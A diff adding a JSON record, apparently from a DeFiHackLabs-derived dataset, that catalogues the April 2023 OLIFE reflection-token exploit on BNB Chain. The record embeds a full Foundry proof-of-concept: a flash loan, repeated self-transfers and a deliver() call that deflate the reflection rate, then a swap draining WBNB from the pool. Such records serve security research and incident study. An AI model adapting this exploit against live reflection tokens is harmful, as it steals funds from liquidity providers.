@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230419_olife",
+  "slug": "olife_reflectiontoken",
+  "vuln_type": "Reflection token",
+  "protocol_name": "OLIFE",
+  "attack_date": "2023-04-19",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "OLIFE - Reflection token - Lost: ~32 WBNB - Lost: ~32 WBNB",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/BeosinAlert/status/1648520494516420608\n// @TX\n// https://bscscan.com/tx/0xa21692ffb561767a74a4cbd1b78ad48151d710efab723b1efa5f1e0147caab0a\n// @Summary\n// The attacker called the `transfer()` and `deliver()` functions to reduce the number of rSupply and tSupply.\n// The value of rate is thus calculated less, increasing the number of reflected tokens in the pair,\n// Finally directly call swap to withdraw $WBNB from the pair.\n\ninterface IOceanLife {\n    function approve(address spender, uint256 amount) external returns (bool);\n    function balanceOf(\n        address account\n    ) external view returns (uint256);\n    function deliver(\n        uint256 tAmount\n    ) external;\n    function transfer(address recipient, uint256 amount) external returns (bool);\n}\n\ncontract ContractTest is Test {\n    uint256 internal constant FLASHLOAN_WBNB_AMOUNT = 969 * 1e18;\n\n    IERC20 constant WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IOceanLife constant OLIFE = IOceanLife(0xb5a0Ce3Acd6eC557d39aFDcbC93B07a1e1a9e3fa);\n    IPancakeRouter constant pancakeRouter = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n    IPancakePair constant OLIFE_WBNB_LPPool = IPancakePair(0x915C2DFc34e773DC3415Fe7045bB1540F8BDAE84);\n\n    address constant dodo = 0xFeAFe253802b77456B4627F8c2306a9CeBb5d681;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() external {\n        cheats.createSelectFork(\"bsc\", 27_470_678);\n    }\n\n    function testExploit() external {\n        DVM(dodo).flashLoan(FLASHLOAN_WBNB_AMOUNT, 0, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\"[End] Attacker WBNB balance after exploit\", WBNB.balanceOf(address(this)), 18);\n    }\n\n    function loopTransfer(\n        uint256 num\n    ) internal {\n        uint256 i;\n        while (i < num) {\n            uint256 amount = OLIFE.balanceOf(address(this));\n            OLIFE.transfer(address(this), amount);\n            i++;\n        }\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        WBNB.approve(address(pancakeRouter), type(uint256).max);\n\n        address[] memory swapPath = new address[](2);\n        swapPath[0] = address(WBNB);\n        swapPath[1] = address(OLIFE);\n        pancakeRouter.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            FLASHLOAN_WBNB_AMOUNT, 0, swapPath, address(this), block.timestamp\n        );\n        /*  \n            Reflection calculations\n            Rate = rSupply / tSupply (Excluded users are not counted in the supply)\n            balanceOf(pair) = rOwned[pair] / currentRate  \n        */\n        emit log_named_decimal_uint(\n            \"[INFO] OLIFE amount in pair before the currentRate reduction\",\n            OLIFE.balanceOf(address(OLIFE_WBNB_LPPool)),\n            9\n        );\n        loopTransfer(19);\n\n        OLIFE.deliver(66_859_267_695_870_000);\n\n        emit log_named_decimal_uint(\n            \"[INFO] OLIFE amount in pair after the currentRate reduction\",\n            OLIFE.balanceOf(address(OLIFE_WBNB_LPPool)),\n            9\n        );\n\n        (uint256 oldOlifeReserve, uint256 bnbReserve,) = OLIFE_WBNB_LPPool.getReserves();\n        uint256 newolifeReserve = OLIFE.balanceOf(address(OLIFE_WBNB_LPPool));\n        uint256 amountin = newolifeReserve - oldOlifeReserve;\n        uint256 swapAmount = amountin * 9975 * bnbReserve / (oldOlifeReserve * 10_000 + amountin * 9975);\n\n        //swap OLIFE to WBNB\n        OLIFE_WBNB_LPPool.swap(0, swapAmount, address(this), \"\");\n\n        // repay\n        WBNB.transfer(address(dodo), FLASHLOAN_WBNB_AMOUNT);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-04/OLIFE_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~32 WBNB"
+  }
+}
